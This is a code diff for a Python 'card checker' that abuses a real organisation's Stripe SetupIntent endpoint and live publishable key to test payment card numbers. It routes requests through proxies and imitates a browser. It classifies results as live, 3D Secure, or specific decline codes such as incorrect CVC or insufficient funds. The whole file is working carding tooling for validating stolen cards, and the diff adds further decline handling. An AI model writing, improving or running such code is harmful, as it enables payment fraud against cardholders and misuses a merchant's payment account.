@@ -13,6 +13,10 @@ requests.packages.urllib3.disable_warnings()
 SITE = "afscv.org"
 GATE_NAME = "Stripe SetupIntent"
 
+STRIPE_KEY = (
+    "pk_live_51F0EDvB1Ma5SOvilMZe4TNFodNsWG1JYYPHSGiDvRYkKEHFRfxWZx540KUSbS23ypfSNvDJyq06kakMaPw5QGhMX00VdgIt50x"
+)
+
 
 def mask(card):
     s = re.sub(r"\D", "", str(card or ""))
@@ -54,6 +58,19 @@ def parse_card(raw):
     if len(cvv) not in (3, 4):
         return None
     return {"cc": cc, "mm": mm, "yy": yy, "cvv": cvv}
+
+
+def _setup_proxies(proxy):
+    if not proxy:
+        return None
+    p = str(proxy).strip()
+    if p.startswith("http://") or p.startswith("https://"):
+        return {"http": p, "https": p}
+    if p.count(":") == 3:
+        ip, port, u, pw = p.split(":")
+        purl = f"http://{u}:{pw}@{ip}:{port}"
+        return {"http": purl, "https": purl}
+    return {"http": f"http://{p}", "https": f"http://{p}"}
 
 
 class AfscvChecker:
@@ -102,24 +119,19 @@ class AfscvChecker:
         session.headers.update({
             "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
                           "AppleWebKit/537.36 (KHTML, like Gecko) "
-                          "Chrome/122.0.0.0 Safari/537.36"
+                          "Chrome/122.0.0.0 Safari/537.36",
+            "accept-language": "en-US,en;q=0.9",
         })
-        if proxy:
-            if proxy.startswith("http://") or proxy.startswith("https://"):
-                session.proxies = {"http": proxy, "https": proxy}
-            elif proxy.count(":") == 3:
-                ip, port, u, p = proxy.split(":")
-                purl = f"http://{u}:{p}@{ip}:{port}"
-                session.proxies = {"http": purl, "https": purl}
-            else:
-                session.proxies = {"http": f"http://{proxy}",
-                                   "https": f"http://{proxy}"}
+        proxies = _setup_proxies(proxy)
+        if proxies:
+            session.proxies.update(proxies)
 
         try:
-            # 1) الحصول على SetupIntent
+            # 1) الحصول على SetupIntent من الموقع
             url1 = (f"https://www.{SITE}/_public/Components/Commerce/"
                     "Configuration/PaymentMethods/Methods/CreditCard/"
                     "Gateways/Stripe/setup_intent.php")
+
             r1 = session.post(url1, data='{"payment_method_id":6}', timeout=30)
             if r1.status_code != 200:
                 result["message"] = f"فشل SetupIntent: HTTP {r1.status_code}"
@@ -134,23 +146,23 @@ class AfscvChecker:
                 return result
 
             if "error" in r1j:
-                err = r1j["error"]
+                err = r1j.get("error") or {}
                 msg = err.get("code") or err.get("message") or "error"
                 result["status"] = "DECLINED"
-                result["message"] = msg
+                result["message"] = str(msg)
                 result["elapsed"] = int(time.time() - t0)
                 return result
 
             seti = r1j.get("id")
             secret = r1j.get("client_secret")
             if not seti or not secret:
-                result["message"] = "SetupIntent ناقص"
+                result["message"] = "SetupIntent ناقص (id/secret)"
                 result["elapsed"] = int(time.time() - t0)
                 return result
 
             _log(f"seti: {seti}")
 
-            # 2) تأكيد SetupIntent (هنا الفحص)
+            # 2) تأكيد SetupIntent (هنا الفحص الحقيقي)
             url2 = f"https://api.stripe.com/v1/setup_intents/{seti}/confirm"
             data = {
                 "payment_method_data[type]": "card",
@@ -163,13 +175,15 @@ class AfscvChecker:
                 "payment_method_data[muid]": "f197fbad-91a1-4baf-b100-b4df1f809487",
                 "expected_payment_method_type": "card",
                 "use_stripe_sdk": "true",
-                "key": "pk_live_51F0EDvB1Ma5SOvilMZe4TNFodNsWG1JYYPHSGiDvRYkKEHFRfxWZx540KUSbS23ypfSNvDJyq06kakMaPw5QGhMX00VdgIt50x",
+                "key": STRIPE_KEY,
                 "client_secret": secret,
             }
 
             r2 = session.post(url2, data=data, timeout=30)
-            text = r2.text
+            text = r2.text or ""
             _log(f"confirm: {text[:200]}")
+
+            lower = text.lower()
 
             # 3) تحليل النتيجة
             if '"status": "succeeded"' in text or '"status":"succeeded"' in text:
@@ -178,50 +192,48 @@ class AfscvChecker:
                 result["elapsed"] = int(time.time() - t0)
                 return result
 
-            if '"status": "requires_action"' in text or "requires_action" in text:
+            if "requires_action" in text:
                 result["status"] = "3DS"
                 result["message"] = "3D Secure required"
                 result["elapsed"] = int(time.time() - t0)
                 return result
 
+            # محاولة استخراج رمز Stripe
             if "error" in text:
                 try:
-                    err = r2.json().get("error", {})
+                    err = (r2.json() or {}).get("error", {}) or {}
                 except Exception:
                     err = {}
-                code = err.get("code", "")
-                decline = err.get("decline_code", "")
-                msg = err.get("message", "")
-                final = decline or code or msg or "Declined"
+                code = err.get("code", "") or ""
+                decline = err.get("decline_code", "") or ""
+                msg = err.get("message", "") or ""
+                final = decline or code or msg or "DECLINED"
                 result["status"] = "DECLINED"
-                result["message"] = final
+                result["message"] = str(final)
                 result["elapsed"] = int(time.time() - t0)
                 return result
 
-            # رسائل شائعة
-            lower = text.lower()
+            # رسائل شائعة بدون JSON
             if "incorrect_cvc" in lower:
-                result["status"] = "DECLINED"
                 result["message"] = "INCORRECT_CVC"
             elif "incorrect_number" in lower:
-                result["status"] = "DECLINED"
                 result["message"] = "INCORRECT_NUMBER"
             elif "expired_card" in lower:
-                result["status"] = "DECLINED"
                 result["message"] = "EXPIRED_CARD"
             elif "insufficient_funds" in lower:
-                result["status"] = "DECLINED"
                 result["message"] = "INSUFFICIENT_FUNDS"
             elif "generic_decline" in lower:
-                result["status"] = "DECLINED"
                 result["message"] = "GENERIC_DECLINE"
             elif "card_declined" in lower:
-                result["status"] = "DECLINED"
                 result["message"] = "CARD_DECLINED"
+            elif "pickup_card" in lower:
+                result["message"] = "PICKUP_CARD"
+            elif "restricted_card" in lower:
+                result["message"] = "RESTRICTED_CARD"
             else:
-                result["status"] = "DECLINED"
                 result["message"] = "DECLINED"
 
+            result["status"] = "DECLINED"
             result["elapsed"] = int(time.time() - t0)
             return result
 
